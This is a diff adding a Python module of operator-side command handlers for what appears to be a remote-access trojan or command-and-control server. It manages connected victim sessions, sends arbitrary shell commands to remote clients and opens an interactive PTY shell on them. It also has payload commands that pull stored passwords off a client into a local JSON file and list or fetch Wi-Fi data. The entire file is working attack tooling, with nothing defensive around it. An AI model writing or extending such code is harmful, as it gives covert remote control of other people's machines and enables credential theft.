@@ -1,0 +1,419 @@
+import json
+import os
+import select
+import socket
+import sys
+import termios
+import threading
+import tty
+from typing import TYPE_CHECKING, List, Optional
+
+from werkzeug.utils import secure_filename
+
+from ..core.logger import log
+from ..utils.commands import ALL_COMMAND_GROUPS, CommandID
+
+if TYPE_CHECKING:
+    from ..core.server import Server
+
+__all__ = [
+    "handle_server_only",
+    "handle_client_specific",
+    "handle_app_specific",
+    "handle_universal",
+    "handle_other",
+    "print_help",
+]
+
+# Prefix → section title mapping (order matters)
+_PREFIX_TITLES: dict[str, str] = {
+    ":": "Server commands  (prefix :)",
+    "@": "App / payload commands  (prefix @)",
+    "": "Client / universal commands  (no prefix)",
+}
+
+
+def print_help() -> None:
+    """Render the help table dynamically from the command registry."""
+    cyan = "\033[1;36m"
+    white = "\033[0m"
+    dim = "\033[2m"
+
+    # Group commands by their prefix, preserving prefix title order
+    groups: dict[str, list[tuple[str, str]]] = {p: [] for p in _PREFIX_TITLES}
+    for group in ALL_COMMAND_GROUPS:
+        for cmd in group:
+            key = cmd.prefix if cmd.prefix in groups else ""
+            groups[key].append((cmd.full_usage(), cmd.description))
+
+    # Add the catch-all shell entry under the empty-prefix group
+    groups[""].append(("<any shell command>", "Execute directly on the remote client"))
+
+    print()
+    for prefix, title in _PREFIX_TITLES.items():
+        rows = groups[prefix]
+        if not rows:
+            continue
+        print(f"  {cyan}{title}{white}")
+        col_w = max(len(r[0]) for r in rows) + 4
+        for usage, desc in rows:
+            print(f"    {usage:<{col_w}}{dim}{desc}{white}")
+
+
+# Handler functions
+def handle_server_only(
+    server: "Server",
+    command: str,
+    client: Optional[socket.socket],
+) -> Optional[bool]:
+    lc = command.lower()
+
+    if lc == CommandID.HELP:
+        print_help()
+        return True
+
+    elif lc in (CommandID.CLEAR, CommandID.CLS, CommandID.CLEAN):
+        server.terminal_wipe("clean" if lc == CommandID.CLEAN else "clear")
+        return True
+
+    elif lc.startswith(CommandID.TARGET_ENDPOINT.split()[0]):  # "target"
+        sub = lc.removeprefix("target").strip()
+        if sub == "endpoint":
+            if not client:
+                log("No active session selected.", severity="error")
+                return True
+            # Find the address of the selected client
+            for sid, c in server.clients.items():
+                if c["socket"] == client:
+                    log(
+                        f"    IP   -> {c['address'][0]}\n    PORT -> {c['address'][1]}",
+                        severity="info",
+                        heading=f"Session [{sid}] Target:",
+                    )
+            return True
+
+    elif lc == CommandID.SESSIONS:
+        if not server.clients:
+            log("No active clients connected.", severity="warning")
+            return True
+        print()
+        print("  \033[1;36mActive Sessions\033[0m")
+        for sid, ctx in server.clients.items():
+            state = " [*]" if server.active_session_id == sid else ""
+            print(
+                f"    [{sid}]{state} {ctx['username']}@{ctx['hostname']} (pwd: {ctx['pwd']})"
+            )
+        return True
+
+    elif lc.startswith(CommandID.SESSION + " "):
+        sid = command[len(CommandID.SESSION) + 1 :].strip()
+        if sid in server.clients:
+            server.active_session_id = sid
+        else:
+            log(f"Session '{sid}' not found.", severity="error")
+        return True
+
+    elif (
+        lc == CommandID.CLOSE
+        or lc.startswith(CommandID.CLOSE + " ")
+        or lc.startswith(CommandID.KILL + " ")
+    ):
+        parts = command.split(" ", 1)
+        base_cmd = parts[0].lstrip(":")
+        target_sid = parts[1].strip() if len(parts) > 1 else None
+
+        if base_cmd == CommandID.KILL:
+            if not target_sid:
+                log("Usage: :kill <id>", severity="error")
+                return True
+
+        if target_sid:
+            if target_sid not in server.clients:
+                log(f"Session '{target_sid}' not found.", severity="error")
+                return True
+            confirmation = (
+                input(f"Are you sure you want to kill session {target_sid}? [Y/n] ")
+                .strip()
+                .lower()
+            )
+            if confirmation not in ("y", "yes", ""):
+                return True
+            target_sock = server.clients[target_sid]["socket"]
+            server.send_json(
+                target_sock, {"type": "command", "content": "close_signal"}
+            )
+            server.close(target_sock)
+            del server.clients[target_sid]
+            if server.active_session_id == target_sid:
+                server.active_session_id = None
+            log(f"Session {target_sid} terminated.", severity="success")
+            return True
+        else:
+            # Terminate all
+            confirmation = (
+                input(
+                    "Are you sure you want to close ALL sessions and shutdown the server? [Y/n] "
+                )
+                .strip()
+                .lower()
+            )
+            if confirmation not in ("y", "yes", ""):
+                return True
+            for sid, ctx in list(server.clients.items()):
+                server.send_json(
+                    ctx["socket"], {"type": "command", "content": "close_signal"}
+                )
+                server.close(ctx["socket"])
+            server.clients.clear()
+            server.socket.close()
+            raise SystemExit(0)
+
+    elif lc.startswith(CommandID.ECHO):
+        echo_content = command.removeprefix("echo").lstrip()
+        if ">>" in echo_content:
+            content, path = echo_content.split(">>", 1)
+            if path.strip():
+                with open(path.strip(), "a") as f:
+                    f.write(content.rstrip())
+        elif ">" in echo_content:
+            content, path = echo_content.split(">", 1)
+            if path.strip():
+                with open(path.strip(), "w") as f:
+                    f.write(content.rstrip())
+        else:
+            if echo_content:
+                print(echo_content)
+        return True
+
+    else:
+        log(
+            "Unknown server command. Type :help for usage.",
+            severity="error",
+            heading="Not Found",
+        )
+        return True
+
+    return None
+
+
+def handle_client_specific(
+    server: "Server",
+    client: socket.socket,
+    command: str,
+) -> Optional[bool]:
+    lc = command.lower()
+
+    if lc in (CommandID.PWD, CommandID.CD):
+        server.send_json(client, {"type": "command", "content": CommandID.PWD})
+        response = server.read_json(client)
+        msg = server.print_response(response)
+        if msg:
+            server._current_dir = msg
+
+    elif lc.startswith(CommandID.CD + " "):
+        server.send_json(client, {"type": "command", "content": command})
+        response = server.read_json(client)
+        msg = server.print_response(response, show_output=False)
+        if msg:
+            server._current_dir = msg
+
+    return None
+
+
+def handle_app_specific(
+    server: "Server",
+    client: socket.socket,
+    command: str,
+) -> Optional[bool]:
+    server.send_json(client, {"type": "command", "content": command})
+    response = server.read_json(client)
+
+    if not response:
+        return None
+
+    content = str(response.get("content", ""))
+
+    if command == CommandID.GET_PASSWORDS:
+        input_text = input("\033[1;36mFilename >> ")
+        filename, ext = os.path.splitext(input_text.strip())
+        fullname = secure_filename(filename + (ext if ext else ".json"))
+
+        if os.path.exists(fullname):
+            log("File already exists. Overwrite?", severity="warning")
+            if input("\033[1;31mY/n: ").lower() in ("n", "no"):
+                return None
+
+        with open(fullname, "w") as f:
+            try:
+                json.dump(json.loads(content), f, indent=4)
+            except json.JSONDecodeError:
+                f.write(content)
+
+        log(f"Password(s) saved to {fullname}", severity="success")
+
+    elif command in (CommandID.LIST_WIFI,) or command.startswith(CommandID.GET_WIFI):
+        sys.stdout.write(content + "\n")
+
+    return None
+
+
+def handle_universal(
+    server: "Server",
+    client: socket.socket,
+    command: str,
+) -> Optional[bool]:
+    server.send_json(client, {"type": "command", "content": command})
+    if command.lower() == CommandID.EXIT:
+        # Find which session ID this client belongs to
+        target_sid = None
+        for sid, ctx in list(server.clients.items()):
+            if ctx["socket"] == client:
+                target_sid = sid
+                break
+
+        server.close(client)
+        if target_sid:
+            del server.clients[target_sid]
+            if server.active_session_id == target_sid:
+                server.active_session_id = None
+            log(f"Session {target_sid} gracefully exited.", severity="info")
+        return True
+    return None
+
+
+def handle_pty_session(
+    server: "Server",
+    client: socket.socket,
+    command: str = "",
+) -> Optional[bool]:
+    """
+    PTY passthrough mode.
+
+    Sends the command to the client's persistent PTY, then puts the server
+    terminal into raw mode and streams bytes in both directions until the
+    user presses Ctrl+] (ASCII 29) to escape back to the command prompt.
+    """
+    # 1. Send command to client's PTY (append newline so shell executes it)
+    cmd_payload = command + "\n" if command else ""
+    server.send_json(client, {"type": "pty_cmd", "content": cmd_payload})
+
+    # 2. Forward current terminal size so PTY renders correctly
+    try:
+        ts = os.get_terminal_size()
+        server.send_json(
+            client,
+            {"type": "pty_resize", "rows": ts.lines, "cols": ts.columns},
+        )
+    except OSError:
+        pass
+
+    # 3. Save current terminal attrs, enter raw mode
+    fd = sys.stdin.fileno()
+    old_attrs: List[object] = []
+    is_tty = os.isatty(fd)
+    if is_tty:
+        try:
+            old_attrs = termios.tcgetattr(fd)  # type: ignore[assignment]
+            tty.setraw(fd)
+            log(
+                "Server terminal set to RAW mode. PTY input streaming started.",
+                severity="debug",
+            )
+        except termios.error as e:
+            log(f"Failed to set raw mode: {e}", severity="warning")
+    else:
+        log(
+            "Server stdin is not a TTY. PTY interactivity may be limited.",
+            severity="warning",
+        )
+
+    stop_event = threading.Event()
+
+    # 4. Thread A: server stdin → pty_input to client
+    def _forward_stdin() -> None:
+        ESCAPE = b"\x1d"  # Ctrl+]
+        while not stop_event.is_set():
+            try:
+                # Read from raw stdin
+                chunk = os.read(fd, 256)
+                if not chunk:
+                    break
+                if chunk == ESCAPE:
+                    stop_event.set()
+                    server.send_json(client, {"type": "pty_end"})
+                    break
+                # Forward to client
+                server.send_json(
+                    client,
+                    {"type": "pty_input", "data": chunk.hex()},
+                )
+            except OSError as e:
+                log(f"PTY input stream error: {e}", severity="debug")
+                break
+
+    stdin_thread = threading.Thread(
+        target=_forward_stdin, daemon=True, name="pty-stdin"
+    )
+    stdin_thread.start()
+
+    # 5. Main thread: receive pty_output packets, write to stdout
+    try:
+        while not stop_event.is_set():
+            # Use select with a small timeout to avoid blocking read_json
+            # and allow checking the stop_event periodically.
+            readable, _, _ = select.select([client], [], [], 0.1)
+            if not readable:
+                continue
+
+            packet = server.read_json(client)
+            if not packet:
+                stop_event.set()
+                break
+
+            pkt_type = packet.get("type", "")
+
+            if pkt_type == "pty_output":
+                raw_hex = str(packet.get("data", ""))
+                try:
+                    raw_bytes = bytes.fromhex(raw_hex)
+                    sys.stdout.buffer.write(raw_bytes)
+                    sys.stdout.buffer.flush()
+                except ValueError:
+                    pass
+
+            elif pkt_type in ("pty_end", "response"):
+                # Client signalled end, or command returned a JSON response
+                stop_event.set()
+                # If it was a regular response, print it
+                if pkt_type == "response":
+                    server.print_response(dict(packet))
+                break
+
+    finally:
+        stop_event.set()
+        # 6. Restore terminal attrs
+        if old_attrs:
+            try:
+                termios.tcsetattr(fd, termios.TCSADRAIN, old_attrs)  # type: ignore[arg-type]
+            except termios.error:
+                pass
+        sys.stdout.write("\n")
+        sys.stdout.flush()
+
+    return True  # suppress extra newline from caller
+
+
+def handle_other(
+    server: "Server",
+    client: socket.socket,
+    command: str,
+) -> Optional[bool]:
+    """Fallback for unknown commands."""
+    server.send_json(client, {"type": "command", "content": command})
+    response = server.read_json(client)
+
+    if not response:
+        return None
+
+    server.print_response(response, show_output=True)
+    return True
